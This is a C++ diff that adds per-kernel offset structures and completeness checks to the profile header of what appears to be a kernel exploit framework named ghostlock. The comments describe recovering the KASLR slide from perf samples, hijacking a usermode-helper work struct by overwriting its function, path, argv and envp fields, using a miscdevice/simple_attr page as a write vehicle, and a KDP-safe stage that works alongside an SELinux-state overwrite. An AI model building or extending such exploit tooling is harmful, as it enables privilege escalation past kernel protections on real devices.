@@ -228,6 +228,88 @@ namespace ghostlock::profile {
         std::optional<uint64_t> image;
     };
 
+    /* The KDP-safe stage's per-image facts (`umh.*`). All offsets are image
+     * offsets from the image's real `_text`; the native adds
+     * `KIMAGE_TEXT_BASE + text_base_delta + slide` where a text address is
+     * needed and uses `data_alias()` where a data pointer is enough. Every
+     * member is optional: a missing fact disables the stage (fail closed). */
+    struct UmhSlideOffsets {
+        /* Text symbols a perf sample can land on, used to recover the 2 MB
+         * text slide from the sampled IPs. Absent when the image has none. */
+        std::optional<uint64_t> getpid;
+        std::optional<uint64_t> el0_svc_common;
+        std::optional<uint64_t> syscall_trace_enter;
+        std::optional<uint64_t> invoke_syscall;
+        std::optional<uint64_t> do_el0_svc;
+        std::optional<uint64_t> el0t_64_sync_handler;
+    };
+
+    struct UmhHostFacts {
+        std::optional<uint64_t> symbol;
+        std::optional<uint8_t> restorable;
+        /* The original qwords of the fields the hijack overwrites. Present
+         * only when the original is zero or an image pointer; an absent field
+         * is not restorable by the page-free route. */
+        std::optional<uint64_t> func;
+        std::optional<uint64_t> complete;
+        std::optional<uint64_t> path;
+        std::optional<uint64_t> argv;
+        std::optional<uint64_t> envp;
+        std::optional<uint64_t> wait;
+        std::optional<uint64_t> init;
+        std::optional<uint64_t> cleanup;
+    };
+
+    /* The miscdevice/simple_attr page carrier: the stage's write vehicle for
+     * the text `work.func` (the page-free route cannot store it). Symbols are
+     * image offsets in the image's own pointer form; the layout fields are
+     * struct-member offsets (0 for the first member is valid, hence
+     * optional). */
+    struct UmhCarrierFacts {
+        std::optional<uint64_t> misc_list;
+        std::optional<uint64_t> uinput_misc;
+        std::optional<uint64_t> simple_attr_write;
+        std::optional<uint64_t> simple_attr_read;
+        std::optional<uint64_t> debugfs_u64_set;
+        std::optional<uint64_t> debugfs_u64_get;
+        std::optional<uint64_t> default_llseek;
+        std::optional<uint32_t> miscdevice_minor;
+        std::optional<uint32_t> miscdevice_fops;
+        std::optional<uint32_t> miscdevice_list;
+        std::optional<uint32_t> simple_attr_set;
+        std::optional<uint32_t> simple_attr_data;
+        std::optional<uint32_t> simple_attr_fmt;
+        std::optional<uint32_t> simple_attr_mutex;
+        std::optional<uint32_t> fops_owner;
+        std::optional<uint32_t> fops_llseek;
+        std::optional<uint32_t> fops_read;
+        std::optional<uint32_t> fops_write;
+    };
+
+    struct UmhFacts {
+        std::optional<int64_t> text_base_delta;
+        std::optional<uint64_t> exec_work;
+        std::optional<uint32_t> work_func;
+        std::optional<uint32_t> sub_work;
+        std::optional<uint32_t> sub_complete;
+        std::optional<uint32_t> sub_path;
+        std::optional<uint32_t> sub_argv;
+        std::optional<uint32_t> sub_envp;
+        std::optional<uint32_t> sub_wait;
+        std::optional<uint32_t> sub_init;
+        std::optional<uint32_t> sub_cleanup;
+        std::optional<uint32_t> sub_data;
+        std::optional<uint32_t> comp_done;
+        std::optional<uint32_t> comp_wait;
+        std::optional<uint32_t> comp_task_list;
+        UmhSlideOffsets slide;
+        UmhHostFacts key_gc;
+        UmhHostFacts binder;
+        UmhHostFacts netstamp;
+        UmhHostFacts bio_dirty;
+        UmhCarrierFacts carrier;
+    };
+
     struct kernel_offsets {
         const char *uname_r;
         uint8_t route;
@@ -239,6 +321,7 @@ namespace ghostlock::profile {
         KernelMisc misc;
         SelinuxFieldOffsets selinux;
         W1ScratchSpec w1_scratch;
+        UmhFacts umh;
         RouteGeometry geometry;
         struct execution_settings execution;
 
@@ -537,6 +620,43 @@ namespace ghostlock::profile {
         [[nodiscard]] std::optional<uint64_t> w1_scratch_image() const noexcept {
             return loaded_ ? values_.w1_scratch.image : std::nullopt;
         }
+
+        /* The KDP-safe stage facts. A profile without a complete core set has
+         * no stage: the caller must not substitute defaults. */
+        [[nodiscard]] const UmhFacts &umh() const noexcept { return values_.umh; }
+
+        [[nodiscard]] bool has_umh() const noexcept {
+            if (!loaded_) return false;
+            const UmhFacts &u = values_.umh;
+            const UmhCarrierFacts &c = u.carrier;
+            return u.text_base_delta.has_value() && u.exec_work.has_value() &&
+                   u.work_func.has_value() && u.sub_complete.has_value() &&
+                   u.sub_path.has_value() && u.sub_argv.has_value() &&
+                   u.sub_envp.has_value() && u.sub_wait.has_value() &&
+                   u.sub_init.has_value() && u.sub_cleanup.has_value() &&
+                   u.comp_done.has_value() && u.comp_wait.has_value() &&
+                   u.comp_task_list.has_value() &&
+                   c.misc_list.has_value() && c.uinput_misc.has_value() &&
+                   c.simple_attr_write.has_value() &&
+                   c.simple_attr_read.has_value() &&
+                   c.debugfs_u64_set.has_value() &&
+                   c.debugfs_u64_get.has_value() &&
+                   c.default_llseek.has_value() &&
+                   c.miscdevice_minor.has_value() &&
+                   c.miscdevice_fops.has_value() &&
+                   c.miscdevice_list.has_value() &&
+                   c.simple_attr_set.has_value() &&
+                   c.simple_attr_data.has_value() &&
+                   c.simple_attr_fmt.has_value() &&
+                   c.simple_attr_mutex.has_value() &&
+                   c.fops_owner.has_value() && c.fops_llseek.has_value() &&
+                   c.fops_read.has_value() && c.fops_write.has_value();
+        }
+
+        /* The carrier is part of the stage: without it the host's text
+         * `work.func` cannot be written, so a profile that states only the
+         * core `umh` facts keeps the stage disabled (fail closed). */
+        [[nodiscard]] bool has_carrier() const noexcept { return has_umh(); }
 
         /* The byte of the W1 value that lands on `selinux_state.initialized`.
          * A profile fact when the `selinux` block states it; otherwise
